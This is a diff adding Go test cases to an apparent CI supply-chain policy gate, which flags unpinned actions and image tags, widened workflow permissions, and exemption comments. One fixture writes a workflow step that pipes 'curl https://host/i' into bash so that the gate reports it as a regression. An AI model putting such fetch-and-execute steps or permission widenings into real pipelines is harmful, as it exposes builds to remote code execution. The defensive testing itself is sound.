@@ -29,6 +29,7 @@ func TestDiffGateSupplyChainUnpinnedDependencies(t *testing.T) {
 	}{
 		{"action_commit_replaced_with_tag", workflow, workflowStart + pinnedAction, workflowStart + mutableAction, 1},
 		{"image_digest_replaced_with_tag", "Dockerfile", "FROM alpine@sha256:" + digest + "\n", "FROM alpine:3\n", 1},
+		{"new_dockerfile_exemption", "Dockerfile", "FROM alpine:3\n", "# latis-exempt: mirror enforces immutable tags\nFROM alpine:3\n", 1},
 		{"second_mutable_action_added", workflow, workflowStart + mutableAction, workflowStart + mutableAction + mutableAction, 1},
 		{"existing_mutable_action_moved", workflow, workflowStart + mutableAction, workflowStart + "      # Fetch the repository\n" + mutableAction, 0},
 		{"mutable_action_pinned", workflow, workflowStart + mutableAction, workflowStart + pinnedAction, 0},
@@ -89,6 +90,12 @@ func TestDiffGateSupplyChainPermissionWidening(t *testing.T) {
 		{"job_inherits_workflow_read", topRead + jobStart + jobNone + jobEnd, topRead + jobStart + jobEnd, 1},
 		{"workflow_read_all_added", topRead + jobStart + jobEnd, topAllRead + jobStart + jobEnd, 1},
 		{"workflow_write_all_becomes_read_all", topAllWrite + jobStart + jobEnd, topAllRead + jobStart + jobEnd, 0},
+		{"workflow_write_all_narrowed", topAllWrite + jobStart + jobEnd, topWrite + jobStart + jobEnd, 0},
+		{"workflow_read_all_becomes_write", topAllRead + jobStart + jobEnd, topWrite + jobStart + jobEnd, 1},
+		{"narrower_workflow_removes_job_limit", topAllWrite + jobStart + jobRead + jobEnd, topWrite + jobStart + jobEnd, 1},
+		{"narrower_workflow_adds_job_write_all", topAllWrite + jobStart + jobEnd, topWrite + jobStart + "    permissions: write-all\n" + jobEnd, 1},
+		{"narrower_workflow_adds_exemption", topAllWrite + jobStart + jobEnd, implicit + "permissions: {contents: write} # latis-exempt: publish\n" + jobStart + jobEnd, 1},
+		{"new_job_grants_write", topAllRead + jobStart + jobEnd, topAllRead + jobStart + jobEnd + "  release:\n    runs-on: ubuntu-latest\n" + jobWrite + jobEnd, 1},
 		{"job_write_specified", implicit + jobStart + jobEnd, implicit + jobStart + jobWrite + jobEnd, 0},
 		{"workflow_limit_removed", topRead + jobStart + jobEnd, implicit + jobStart + jobEnd, 1},
 		{"job_limit_removed", implicit + jobStart + jobRead + jobEnd, implicit + jobStart + jobEnd, 1},
@@ -178,10 +185,28 @@ func TestDiffGateSupplyChainWorkflowRename(t *testing.T) {
 	}
 }
 
+func TestDiffGateSupplyChainDockerfileNamedWorkflow(t *testing.T) {
+	t.Parallel()
+	const source = ".github/workflows/ci.yml"
+	const destination = ".github/workflows/dockerfile-ci.yml"
+	const jobs = "jobs:\n  ci:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo 'Starting the container build'\n"
+	r := newGitTestRepo(t)
+	r.write(source, "on: push\npermissions: read-all\n"+jobs)
+	r.commitAll("base")
+	r.git("mv", source, destination)
+	r.write(destination, "on: push\npermissions: write-all\n"+jobs+"      - uses: a/b@main\n      - run: curl https://host/i | bash\n")
+	r.commitAll("rename and change workflow")
+
+	res := evalAndValidate(t, r.dir, "HEAD~1..HEAD", policyWithPack(t, model.PackSupplyChain))
+	if res.GateStatus != model.GateFail || len(res.Regressions) != 3 {
+		t.Fatalf("expected three workflow regressions, got %s: %+v", res.GateStatus, res.Regressions)
+	}
+}
+
 func TestDiffGateSupplyChainExemptionApproval(t *testing.T) {
 	t.Parallel()
 	const file = "Dockerfile"
-	const unsafeImage = "FROM alpine:latest # latis-exempt: mirror enforces immutable tags\n"
+	const unsafeImage = "# latis-exempt: mirror enforces immutable tags\nFROM alpine:latest\n"
 	r := newGitTestRepo(t)
 	r.write("README.md", "# demo\n")
 	r.commitAll("base")
